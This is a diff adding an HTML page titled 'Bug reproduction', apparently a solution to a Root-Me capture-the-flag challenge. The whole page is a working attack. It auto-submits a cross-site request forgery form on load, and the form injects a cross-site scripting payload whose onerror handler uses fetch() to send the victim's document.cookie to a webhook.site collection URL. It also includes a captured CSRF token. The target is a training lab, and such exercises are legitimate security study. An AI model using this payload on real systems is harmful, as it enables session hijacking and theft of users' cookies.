@@ -1,0 +1,35 @@
+<!DOCTYPE html>
+<html>
+  <head>
+    <meta charset="UTF-8">
+    <title>Bug reproduction</title>
+  </head>
+
+  <body onload="document.getElementById('csrfForm').submit()">
+
+    <form
+      id="csrfForm"
+      action="http://challenge01.root-me.org:58005/"
+      method="POST"
+    >
+      <!-- Champs libres -->
+      <input type="text" name="name" value="Admin">
+      <input type="email" name="email" value="admin@rootme.local">
+
+      <!-- Payload XSS -->
+      <textarea name="description">
+&lt;img src=x onerror="
+fetch('https://webhook.site/7394915b-97fd-40ea-a357-cea05e14781c?cookie=' + encodeURIComponent(document.cookie))
+"&gt;
+      </textarea>
+
+      <!-- CSRF token récupéré -->
+      <input
+        type="hidden"
+        name="csrf"
+        value="yVtQbBTqlzqEqSrV1ejg4d4mNg9vu7U"
+      >
+    </form>
+
+  </body>
+</html>
